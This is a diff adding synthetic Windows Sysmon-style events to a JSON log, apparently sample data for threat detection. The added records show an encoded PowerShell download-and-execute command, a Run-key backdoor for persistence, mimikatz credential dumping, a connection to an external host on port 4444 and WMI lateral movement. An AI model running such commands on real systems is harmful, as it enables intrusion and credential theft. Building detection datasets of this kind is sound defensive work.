@@ -49,5 +49,56 @@
     "SourceIp": "192.168.1.50",
     "DestinationIp": "192.168.1.200",
     "DestinationPort": "135"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-06-25T04:22:22.326187",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "7587",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEALgAxAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA="
+  },
+  {
+    "EventID": "13",
+    "TimeCreated": "2026-06-25T04:22:22.426866",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
+    "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-06-25T04:22:22.531478",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Temp\\mimikatz.exe",
+    "ProcessId": "1245",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "mimikatz.exe sekurlsa::logonpasswords exit"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-06-25T04:22:22.632724",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "7627",
+    "SourceIp": "192.168.1.50",
+    "SourcePort": "51881",
+    "DestinationIp": "185.220.101.0",
+    "DestinationPort": "4444"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-06-25T04:22:22.734627",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\wmic.exe",
+    "ProcessId": "7626",
+    "SourceIp": "192.168.1.50",
+    "DestinationIp": "192.168.1.200",
+    "DestinationPort": "135"
   }
 ]
